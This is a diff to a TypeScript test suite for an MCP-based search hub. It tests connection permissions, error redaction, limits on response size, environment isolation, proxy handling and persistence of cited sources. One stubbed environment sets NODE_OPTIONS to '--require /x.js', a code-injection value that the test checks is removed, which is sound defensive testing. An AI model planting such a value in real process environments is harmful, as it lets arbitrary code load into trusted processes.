+            sampleTools: (mcpTools ?? []).slice(0, 12).map((t) => ({ name: t.name, readOnly: t.readOnly })),
+          })),
       }),
-    ).rejects.toThrow();
+      connectionUse: async (s, i) => mgr.use(s.taskId, s.runEpoch, i.connectionId, i.operation, { readOnly: true }),
+    });
+    const ext1 = { taskId: "ext-1", runId: "r-1", runEpoch: 1, envId: "local" };
+    mgr.grant("ext-1", 1, [cid]);
+    const listOut = (await handler({ ...ext1, name: "kulo_connections", args: {} })) as { connections: Array<Record<string, unknown>> };
+    expect([listOut.connections[0]?.toolCount, (listOut.connections[0]?.sampleTools as unknown[]).length, listOut.connections[0]?.mcpTools])
+      .toEqual([16, 12, undefined]);
+    const useExt = (sc: typeof ext1, action: string, params?: Record<string, unknown>) => handler({
+      ...sc, name: "kulo_connection_use",
+      args: { connection_id: cid, operation: "mcp", action, ...(params ? { params_json: JSON.stringify(params) } : {}) },
+    });
+    await expect(useExt({ ...ext1, taskId: "ext-2", runId: "r-2" }, "list_tools")).rejects.toThrow();
+    expect(JSON.stringify(await useExt(ext1, "list_tools", { query: "tool_1", limit: 5 }))).toContain("tool_1");
+    expect(JSON.stringify(await useExt(ext1, "call_tool", { tool: "tool_1", arguments: { q: "hi" } }))).toContain("ran:tool_1");
+  });
+});
 
-    // Granted external agent succeeds on list_tools and call_tool
-    const listToolsOut = await handler({
-      ...grantedScope,
-      name: "kulo_connection_use",
-      args: {
-        connection_id: created.id,
-        operation: "mcp",
-        action: "list_tools",
-        params_json: JSON.stringify({ query: "tool_1", limit: 5 }),
+const mkPlan = (adapter: SearchPlanView["adapter"], baseUrl?: string): SearchPlanView => ({
+  id: "mcp-fixture", name: "F", adapter, enabled: true, hasCredential: adapter === "brave",
+  revision: 1, status: "unverified", createdAt: 1, updatedAt: 1, ...(baseUrl ? { baseUrl } : {}),
+});
+const localFetch: typeof fetch = (i, init) => {
+  const req = new Request(i, init);
+  if (new URL(req.url).hostname !== "127.0.0.1") throw new Error("Local only");
+  return fetch(req);
+};
+
+describe("Search MCP transport, stdio isolation & Hub conversation", () => {
+  it("closes sessions on error/abort, classifies failures & rejects bad inputs", async () => {
+    let mode: "err" | "slow" = "err";
+    let aborted = false;
+    const srv = await startSearchMcpFixture({
+      tools: [{ name: "web_search_exa" }],
+      onCall: (_n, _a, sig) => mode === "err"
+        ? { isError: true, content: [{ type: "text", text: "HTTP 401 invalid_api_key fix-sec url=https://s.example" }] }
+        : new Promise((res) => sig.addEventListener("abort", () => {
+          aborted = true;
+          res({ content: [] });
+        }, { once: true })),
+    });
+    registerCleanup(() => srv.close());
+    const callExa = (signal?: AbortSignal) => withSearchMcp(
+      { plan: mkPlan("exa", srv.url), fetch: localFetch, ...(signal ? { signal } : {}) },
+      (s) => s.call("web_search_exa", { query: "q" }),
+    );
+    const errRes = callExa();
+    await expect(errRes).rejects.toMatchObject({
+      failure: { kind: "auth", upstreamStatus: 401, upstreamCode: "invalid_api_key", retryable: false },
+    });
+    await expect(errRes).rejects.not.toThrow("fix-sec");
+    expect(srv.activeSessions).toBe(0);
+
+    mode = "slow";
+    const ac = new AbortController();
+    const rejP = expect(callExa(ac.signal)).rejects.toMatchObject({ name: "AbortError" });
+    await expect.poll(() => srv.calls.length).toBe(2);
+    ac.abort();
+    await rejP;
+    expect(srv.activeSessions).toBe(0);
+    await expect.poll(() => aborted).toBe(true);
+
+    const cyclic = new Error("TimeoutError fix-sec");
+    cyclic.cause = cyclic;
+    for (const [e, exp] of [
+      [{ status: 402, message: "cred fix-sec" }, { kind: "quota", upstreamStatus: 402, retryable: false }],
+      [{ status: 429, message: "rate_limit_exceeded" }, { kind: "rate_limit", upstreamCode: "rate_limit_exceeded", retryable: true }],
+      [new Error("fetch failed", { cause: new Error("ECONNREFUSED fix-sec") }), { kind: "network", retryable: true }],
+      [cyclic, { kind: "timeout" }],
+    ] as const) {
+      const fl = classifySearchMcpError(e).failure;
+      expect(fl).toMatchObject(exp);
+      expect(JSON.stringify(fl)).not.toContain("fix-sec");
+    }
+    const http = vi.fn();
+    await expect(withSearchMcp({ plan: mkPlan("tavily"), fetch: http }, async () => null))
+      .rejects.toMatchObject({ failure: { kind: "auth" } });
+    await expect(withSearchMcp({ plan: mkPlan("exa", "https://u:p@mcp.example.com/mcp"), fetch: http }, async () => null))
+      .rejects.toMatchObject({ failure: { kind: "invalid_request" } });
+    expect(http).not.toHaveBeenCalled();
+  });
+
+  it.each([[false, "application/json"], [true, "application/json"], [false, "text/event-stream"]] as const)(
+    "rejects oversized HTTP bodies (cl=%s, %s)",
+    async (hasLen, contentType) => {
+      let cancelled = false;
+      const pulls: number[] = [];
+      const http: typeof fetch = async () => {
+        const idx = pulls.push(0) - 1;
+        const stream = new ReadableStream<Uint8Array>({
+          pull(c) {
+            pulls[idx] = (pulls[idx] ?? 0) + 1;
+            c.enqueue(new Uint8Array(512 * 1024));
+          },
+          cancel() { cancelled = true; },
+        });
+        return new Response(stream, { headers: { "content-type": contentType, ...(hasLen ? { "content-length": "3000000" } : {}) } });
+      };
+      await expect(withSearchMcp({ plan: mkPlan("exa", "https://mcp.example.com/mcp"), fetch: http }, async () => null))
+        .rejects.toMatchObject({ failure: { kind: "upstream" } });
+      expect([cancelled, Math.max(...pulls) <= 7]).toEqual([true, true]);
+    },
+  );
+
+  it("isolates Brave/Duck stdio env, NO_PROXY, official stdio servers & proxy boot", async () => {
+    stubEnv({ OPENAI_API_KEY: "u", BRAVE_API_KEY: "o", PI_CODING_AGENT_DIR: "/g/pi", NODE_OPTIONS: "--require /x.js", HOME: "/h" });
+    const brave = searchMcpStdioEnvironment({ plan: mkPlan("brave"), apiKey: "active-key" });
+    expect(brave).toMatchObject({
+      BRAVE_API_KEY: "active-key", BRAVE_MCP_TRANSPORT: "stdio",
+      BRAVE_MCP_ENABLED_TOOLS: "brave_llm_context brave_web_search", HOME: "",
+    });
+    expect([brave.OPENAI_API_KEY, brave.PI_CODING_AGENT_DIR, brave.NODE_OPTIONS]).toEqual([undefined, undefined, undefined]);
+    const duck = searchMcpStdioEnvironment({ plan: mkPlan("duckduckgo") }, "/c/pi");
+    expect([duck.PI_CODING_AGENT_DIR, duck.BRAVE_API_KEY, duck.OPENAI_API_KEY, process.env.PI_CODING_AGENT_DIR])
+      .toEqual(["/c/pi", undefined, undefined, "/g/pi"]);
+    stubEnv({ HTTPS_PROXY: "http://127.0.0.1:9999", https_proxy: "", NO_PROXY: "example.com", no_proxy: "" });
+    expect([duckProxyForTarget("https://example.com/a"), duckProxyForTarget("https://duckduckgo.com/")])
+      .toEqual(["", "http://127.0.0.1:9999/"]);
+
+    const bNames = await withSearchMcp({ plan: mkPlan("brave"), apiKey: "dummy" }, async (s) => {
+      expect(s.tools.find((t) => t.name === "brave_llm_context")?.inputSchema.required).toContain("query");
+      return s.tools.map((t) => t.name);
+    });
+    expect(bNames.sort()).toEqual(["brave_llm_context", "brave_web_search"]);
+    const dir = useTempDir("kulo-duck-");
+    const dNames = await withSearchMcp({ plan: mkPlan("duckduckgo"), stateDir: dir }, async (s) => s.tools.map((t) => t.name));
+    expect(dNames).toEqual(expect.arrayContaining(["web_search", "fetch_content", "get_search_content"]));
+    const cfg = path.join(dir, "search-mcp", "duckduckgo", "mcp-fixture", "web-search.json");
+    const raw = await fsp.readFile(cfg, "utf8");
+    expect(JSON.parse(raw)).toMatchObject({
+      allowBrowserCookies: false, ssrf: { trustEnvProxy: false, allowRanges: [] }, provider: "duckduckgo",
+      webSearch: { allowedProviders: ["duckduckgo"] }, searchRouting: { providers: ["duckduckgo"] },
+      fetchRouting: { providers: ["http"], allowRemoteHostedProviders: false },
+      githubClone: { enabled: false }, githubPrIssue: { enabled: false }, geminiWeb: { enabled: false }, image: { enabled: false },
+    });
+    expect(raw).not.toMatch(/apiKey|cookie|native|auto/);
+    expect((await fsp.stat(cfg)).mode & 0o777).toBe(0o600);
+    expect((await fsp.readdir(path.dirname(cfg))).some((n) => n.endsWith(".tmp"))).toBe(false);
+
+    const probe = path.join(dir, "probe.mjs");
+    await fsp.writeFile(probe, 'process.stdout.write(await (await fetch("http://search-probe.example/probe")).text());');
+    const origin = await createMockHttpServer(() => "proxied-stdio-result");
+    const proxy = createServer();
+    const tunnels: string[] = [];
+    const socks = new Set<Duplex>();
+    proxy.on("connect", (req, sock, head) => {
+      tunnels.push(req.url!);
+      const up = connect(origin.port, "127.0.0.1");
+      socks.add(up);
+      socks.add(sock);
+      up.on("error", () => sock.destroy());
+      sock.on("error", () => up.destroy());
+      up.on("connect", () => {
+        sock.write("HTTP/1.1 200 Connection Established\r\n\r\n");
+        if (head.length) up.write(head);
+        up.pipe(sock);
+        sock.pipe(up);
+      });
+    });
+    await new Promise<void>((r) => proxy.listen(0, "127.0.0.1", r));
+    registerCleanup(async () => {
+      for (const s of socks) s.destroy();
+      proxy.closeAllConnections();
+      await new Promise<void>((r) => proxy.close(() => r()));
+    });
+    const req = createRequire(import.meta.url);
+    const origFetch = globalThis.fetch;
+    const pEnv = {
+      ...searchMcpStdioEnvironment({ plan: mkPlan("brave"), apiKey: "fake" }),
+      ...blankEnv("http_proxy HTTPS_PROXY https_proxy ALL_PROXY all_proxy NO_PROXY no_proxy"),
+      HTTP_PROXY: `http://127.0.0.1:${(proxy.address() as { port: number }).port}`,
+    };
+    const out = await promisify(execFile)(
+      process.execPath,
+      ["--import", req.resolve("tsx"), path.resolve("packages/hub/src/search-mcp-stdio.ts"), probe],
+      { env: pEnv, timeout: 10_000 },
+    );
+    expect([out.stdout, tunnels, globalThis.fetch === origFetch])
+      .toEqual(["proxied-stdio-result", ["search-probe.example:80"], true]);
+  }, 25_000);
+
+  it("persists cited search evidence across Hub restart and keeps empty results healthy", async () => {
+    isolateEnv();
+    const realFetch = globalThis.fetch;
+    vi.spyOn(globalThis, "fetch").mockImplementation((i, init) => {
+      const h = new URL(i instanceof Request ? i.url : String(i)).hostname;
+      if (h !== "127.0.0.1" && h !== "localhost" && h !== "[::1]") throw new Error("Local only");
+      return realFetch(i, init);
+    });
+    const url = "https://example.com/verified-doc";
+    const body = "Verified API behavior and recovery.";
+    const S = { type: "string" };
+    const N = { type: "number" };
+    const mkS = (properties: Record<string, unknown>) => ({
+      type: "object", additionalProperties: false, properties, required: Object.keys(properties),
+    });
+    let emptyMode = false;
+    const mcp = await startSearchMcpFixture({
+      tools: [
+        { name: "web_search_exa", inputSchema: mkS({ query: S, objective: S, numResults: N }) },
+        { name: "web_fetch_exa", inputSchema: mkS({ urls: { type: "array", items: S }, maxCharacters: N }) },
+      ],
+      onCall: (name, args) => {
+        if (emptyMode) return { content: [{ type: "text", text: "No" }], structuredContent: { results: [] } };
+        if (name === "web_search_exa") {
+          expect(args.query).toBe("verified API behavior");
+          return { content: [{ type: "text", text: "S" }], structuredContent: { results: [{ title: "Verified doc", url, text: "Brief excerpt." }] } };
+        }
+        expect(args.urls).toEqual([url]);
+        return { content: [{ type: "text", text: "F" }], structuredContent: { results: [{ title: "Verified doc", url, text: body }] } };
       },
     });
-    expect(JSON.stringify(listToolsOut)).toContain("tool_1");
-
-    const callToolOut = await handler({
-      ...grantedScope,
-      name: "kulo_connection_use",
-      args: {
-        connection_id: created.id,
-        operation: "mcp",
-        action: "call_tool",
-        params_json: JSON.stringify({ tool: "tool_1", arguments: { q: "hi" } }),
-      },
+    registerCleanup(() => mcp.close());
+    const stateDir = useTempDir("kulo-mcp-conv-");
+    const answer = `见 [Verified doc](${url})。`;
+    const f = await createHubFixture({
+      prefix: "kulo-mcp-c-", modelId: "conv-m", config: { stateDir, workerEnvIds: [] },
+      orchestrator: [
+        () => toolTurn("web_search", { query: "verified API behavior" }),
+        (ctx) => {
+          expect(JSON.stringify(ctx.messages.find((m) => m.role === "toolResult" && m.toolName === "web_search")))
+            .toContain("Brief excerpt.");
+          return toolTurn("web_fetch", { url });
+        },
+        (ctx) => {
+          expect(JSON.stringify(ctx.messages.find((m) => m.role === "toolResult" && m.toolName === "web_fetch")))
+            .toContain(body);
+          return textTurn(answer);
+        },
+      ],
     });
-    expect(JSON.stringify(callToolOut)).toContain("ran:tool_1");
+    for (const p of (await f.hub.search.snapshot()).plans) await f.hub.search.remove(p.id, p.revision);
+    const plan = await f.hub.search.configure({ name: "Local MCP", adapter: "exa", baseUrl: mcp.url });
+    expect((await (await f.hub.sendUserMessage("搜索 API 并提供来源")).wait(BG)).status).toBe("done");
+    const final = await waitFor<ChatDisplayItem>(async () => {
+      const v = await f.hub.getTopicView("root");
+      if (v.live.busy) return false as unknown as ChatDisplayItem;
+      const hit = v.messages.find((m) => m.text === answer);
+      return hit?.sources?.length ? hit : (false as unknown as ChatDisplayItem);
+    }, 5_000);
+    expect(final).toMatchObject({ role: "assistant", sources: [{ title: "Verified doc", url }] });
+    expect(mcp.calls.map((c) => c.name)).toEqual(["web_search_exa", "web_fetch_exa"]);
+    await vi.waitFor(() => expect(mcp.activeSessions).toBe(0));
+    await f.close();
+
+    const re = await createHubFixture({ prefix: "kulo-mcp-re-", modelId: "conv-m", config: { stateDir, workerEnvIds: [] } });
+    expect((await re.hub.getTopicView("root")).messages.find((m) => m.id === final.id))
+      .toMatchObject({ text: answer, sources: final.sources });
+    expect(mcp.calls).toHaveLength(2);
+    emptyMode = true;
+    const lat = (await re.hub.search.snapshot()).plans.find((p) => p.id === plan.id)!;
+    expect((await re.hub.search.test(lat.id, lat.revision)).sources).toEqual([]);
+    const snap = (await re.hub.search.snapshot()).plans.find((p) => p.id === plan.id);
+    expect(snap).toMatchObject({ status: "ready" });
+    expect(snap).not.toHaveProperty("failure");
+    expect((await re.hub.search.search({ query: "none" })).sources).toEqual([]);
+    expect(mcp.calls).toHaveLength(4);
+    await vi.waitFor(() => expect(mcp.activeSessions).toBe(0));
   });
 });
